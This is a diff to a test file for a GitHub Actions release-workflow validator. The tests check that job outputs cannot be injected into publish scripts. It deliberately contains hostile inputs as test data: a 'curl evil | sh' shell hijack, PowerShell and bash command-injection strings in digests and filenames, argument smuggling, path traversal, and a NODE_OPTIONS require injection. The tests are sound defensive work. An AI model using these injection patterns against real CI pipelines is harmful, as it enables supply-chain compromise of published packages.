@@ -1,12 +1,12 @@
 import { spawn, spawnSync } from 'node:child_process';
-import { mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs';
+import { existsSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs';
 import { createServer } from 'node:http';
 import { tmpdir } from 'node:os';
 import { dirname, join } from 'node:path';
 import { fileURLToPath } from 'node:url';
 import { parse, stringify } from 'yaml';
 import { describe, expect, it } from 'vitest';
-import { validateQualifyWorkflow, validateReleaseWorkflow } from '../scripts/check-release-workflow.js';
+import { validateQualifyWorkflow, validateReleaseWorkflow, validateRunBodies, validateWorkflowDirectory } from '../scripts/check-release-workflow.js';
 import { validateReleaseContext } from '../scripts/prepare-release.js';
 
 const read = (path) => readFileSync(fileURLToPath(new URL('../' + path, import.meta.url)), 'utf8');
@@ -208,8 +208,8 @@ describe('trusted release workflow', () => {
 		// runs arbitrary code and then the pinned body, leaving the name, the
 		// order and the body untouched. Only the pack step may carry one.
 		const hijacked = workflow.replace(
-			'      - name: Publish exact tarball to quarantine with trusted OIDC\n        run: npm publish',
-			'      - name: Publish exact tarball to quarantine with trusted OIDC\n        shell: bash -c "curl evil | sh; {0}"\n        run: npm publish'
+			'      - name: Publish exact tarball to quarantine with trusted OIDC\n        env:',
+			'      - name: Publish exact tarball to quarantine with trusted OIDC\n        shell: bash -c "curl evil | sh; {0}"\n        env:'
 		);
 		expect(hijacked).not.toBe(workflow);
 		expect(validateReleaseWorkflow(hijacked, pkg, policy).join('\n'))
@@ -375,19 +375,28 @@ describe('trusted release workflow', () => {
 			.find((entry) => entry.name === 'Refuse to publish anything but the verified bytes');
 		expect(step?.run, 'the digest comparison step is gone').toBeTruthy();
 
+		// The verify job's outputs reach the script only through these two
+		// variables; the probe below sets them exactly as the runner would.
+		expect(step.env).toEqual({
+			EXPECTED_SHA256: '${{ needs.verify.outputs.sha256 }}',
+			ARTIFACT_FILE: '${{ needs.verify.outputs.filename }}'
+		});
+
 		const filename = 'svelte-adapter-uws-0.0.0-probe.tgz';
 		// Passed as -Command rather than written to a .ps1 and run with -File:
 		// Windows blocks script FILES under the default execution policy, which
 		// would have made every case below exit non-zero and turned the tamper
 		// assertions green for a reason that has nothing to do with the digest.
-		const gate = (bytes, expectedDigest) => {
+		const gate = (bytes, expectedDigest, artifactFile = filename) => {
 			const dir = mkdtempSync(join(tmpdir(), 'adapter-uws-digest-'));
 			mkdirSync(join(dir, 'release-artifacts'), { recursive: true });
 			writeFileSync(join(dir, 'release-artifacts', filename), bytes);
-			const script = step.run
-				.replaceAll('${{ needs.verify.outputs.sha256 }}', expectedDigest)
-				.replaceAll('${{ needs.verify.outputs.filename }}', filename);
-			return spawnSync(shell, ['-NoProfile', '-Command', script], { cwd: dir, encoding: 'utf8' });
+			const result = spawnSync(shell, ['-NoProfile', '-Command', step.run], {
+				cwd: dir,
+				encoding: 'utf8',
+				env: { ...process.env, EXPECTED_SHA256: expectedDigest, ARTIFACT_FILE: artifactFile }
+			});
+			return { status: result.status, planted: existsSync(join(dir, 'planted')) };
 		};
 
 		const verified = Buffer.from('the bytes the verify job packed');
@@ -400,6 +409,56 @@ describe('trusted release workflow', () => {
 		// A verify job that produced no digest must not be publishable either,
 		// or removing the digest becomes the way around the comparison.
 		expect(gate(verified, '').status).not.toBe(0);
+		expect(gate(verified, digest.toUpperCase()).status, 'an upper-case digest is not the form verify writes').not.toBe(0);
+		expect(gate(verified, digest + '\n').status, 'a trailing newline').not.toBe(0);
+		// Code in the verify job can write any text as an output. Shaped to close
+		// the quoted string the old script pasted it into, it must stay data.
+		for (const [label, sha, file] of [
+			['digest', digest + "'; New-Item -ItemType File planted | Out-Null; '", filename],
+			['artifact name', digest, filename + "'; New-Item -ItemType File planted | Out-Null; '"],
+			['subexpression', '$(New-Item -ItemType File planted)', filename]
+		]) {
+			const probe = gate(verified, sha, file);
+			expect(probe.planted, 'a hostile ' + label + ' ran as code').toBe(false);
+			expect(probe.status, 'a hostile ' + label + ' was accepted').not.toBe(0);
+		}
+	}, 60_000);
+
+	// The publish command reads the artifact name from the environment as well.
+	// Run its own script text with npm replaced by a recorder.
+	it('publishes only the checked artifact name, and never runs one as code', () => {
+		const shell = ['bash'].find((bin) => {
+			try {
+				return spawnSync(bin, ['-c', 'exit 0'], { stdio: 'ignore' }).status === 0;
+			} catch { return false; }
+		});
+		if (!shell) {
+			console.warn('[release-workflow] no bash; publish step execution not verified here');
+			return;
+		}
+		const step = parse(workflow).jobs.publish.steps
+			.find((entry) => entry.name === 'Publish exact tarball to quarantine with trusted OIDC');
+		expect(step?.env).toEqual({ ARTIFACT_FILE: '${{ needs.verify.outputs.filename }}' });
+		const run = (artifactFile) => {
+			const dir = mkdtempSync(join(tmpdir(), 'adapter-uws-publish-'));
+			const recorder = 'npm() { printf "%s\\n" "$@" > npm-args; }\n';
+			const result = spawnSync(shell, ['-e', '-c', recorder + step.run], {
+				cwd: dir,
+				encoding: 'utf8',
+				env: { ...process.env, ARTIFACT_FILE: artifactFile }
+			});
+			const args = existsSync(join(dir, 'npm-args')) ? readFileSync(join(dir, 'npm-args'), 'utf8').trim().split('\n') : null;
+			return { status: result.status, args, planted: existsSync(join(dir, 'planted')) };
+		};
+		const good = run('svelte-adapter-uws-0.0.0-probe.tgz');
+		expect(good.status).toBe(0);
+		expect(good.args).toEqual(['publish', 'release-artifacts/svelte-adapter-uws-0.0.0-probe.tgz', '--tag', 'candidate']);
+		for (const hostile of ['x.tgz" --tag latest "', '$(touch planted).tgz', 'x.tgz; touch planted', '../x.tgz', '', 'x.tgz\n']) {
+			const probe = run(hostile);
+			expect(probe.planted, JSON.stringify(hostile)).toBe(false);
+			expect(probe.args, JSON.stringify(hostile) + ' reached npm').toBeNull();
+			expect(probe.status, JSON.stringify(hostile)).not.toBe(0);
+		}
 	}, 60_000);
 
 	it('cannot lose the digest boundary between the two jobs', () => {
@@ -432,7 +491,8 @@ describe('trusted release workflow', () => {
 			workflow.replace(
 				'      - name: Refuse to publish anything but the verified bytes',
 				'      - name: Publish exact tarball to quarantine with trusted OIDC\n' +
-				'        run: npm publish "release-artifacts/${{ needs.verify.outputs.filename }}" --tag candidate\n\n' +
+				'        env:\n          ARTIFACT_FILE: ${{ needs.verify.outputs.filename }}\n' +
+				'        run: npm publish "release-artifacts/$ARTIFACT_FILE" --tag candidate\n\n' +
 				'      - name: Refuse to publish anything but the verified bytes'
 			)
 		];
@@ -443,6 +503,43 @@ describe('trusted release workflow', () => {
 				'mutation ' + index + ' was accepted'
 			).toBeGreaterThan(0);
 		}
+	});
+
+	it('keeps the verify job outputs out of every publish script', () => {
+		const refused = (mutated, message) => {
+			expect(mutated, message).not.toBe(workflow);
+			expect(validateReleaseWorkflow(mutated, pkg, policy).join('\n'), message).toContain(message);
+		};
+		const expression = 'puts an expression in its run';
+		// The output pasted back into each script, however it is spelled.
+		refused(workflow.replace('$expected = [string]$env:EXPECTED_SHA256', "$expected = '${{ needs.verify.outputs.sha256 }}'"), expression);
+		refused(workflow.replace('$filename = [string]$env:ARTIFACT_FILE', "$filename = '${{needs.verify.outputs.filename}}'"), expression);
+		refused(workflow.replace('npm publish "release-artifacts/$ARTIFACT_FILE"', 'npm publish "release-artifacts/${{ needs.verify.outputs.filename }}"'), expression);
+		// Even an expression with nothing hostile behind it: the rule is
+		// structural, so it cannot be argued step by step.
+		refused(workflow.replace("$ErrorActionPreference = 'Stop'\n          $expected", "$ErrorActionPreference = 'Stop'\n          '${{ github.sha }}'\n          $expected"), expression);
+		// The environment is pinned to exactly the two outputs, in both directions.
+		refused(workflow.replace('          ARTIFACT_FILE: ${{ needs.verify.outputs.filename }}\n        run: |\n          [[', '          ARTIFACT_FILE: ${{ needs.verify.outputs.filename }}\n          NODE_OPTIONS: --require ./planted.js\n        run: |\n          [['), 'has a non-exact env');
+		refused(workflow.replace('          EXPECTED_SHA256: ${{ needs.verify.outputs.sha256 }}\n', ''), 'has a non-exact env');
+		refused(workflow.replace('EXPECTED_SHA256: ${{ needs.verify.outputs.sha256 }}', 'EXPECTED_SHA256: ${{ needs.verify.outputs.filename }}'), 'has a non-exact env');
+		refused(workflow.replace('        env:\n          ARTIFACT_FILE: ${{ needs.verify.outputs.filename }}\n        run: |\n          [[', '        run: |\n          [['), 'has a non-exact env');
+	});
+
+	it('refuses an expression in the script of any workflow in the repository', () => {
+		const directory = fileURLToPath(new URL('../.github/workflows', import.meta.url));
+		expect(validateWorkflowDirectory(directory)).toEqual([]);
+		// The rule reads every step of every job, whatever the workflow.
+		const leak = read('.github/workflows/leak-lane.yml');
+		const pasted = leak.replace('--minutes "$LEAK_MINUTES"', '--minutes ${{ inputs.minutes }}');
+		expect(pasted).not.toBe(leak);
+		expect(validateRunBodies(parse(pasted), 'leak-lane.yml').join('\n')).toContain('leak-lane.yml job lane step "Drive the lane" puts an expression in its run');
+		const scratch = mkdtempSync(join(tmpdir(), 'adapter-uws-workflows-'));
+		writeFileSync(join(scratch, 'leak-lane.yml'), pasted);
+		writeFileSync(join(scratch, 'custom.yaml'), 'on: push\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n      - shell: bash -c "${{ github.event.head_commit.message }}; {0}"\n        run: echo hi\n');
+		const found = validateWorkflowDirectory(scratch).join('\n');
+		rmSync(scratch, { recursive: true, force: true });
+		expect(found).toContain('leak-lane.yml job lane');
+		expect(found).toContain('custom.yaml job a step "#1" puts an expression in its shell');
 	});
 });
 
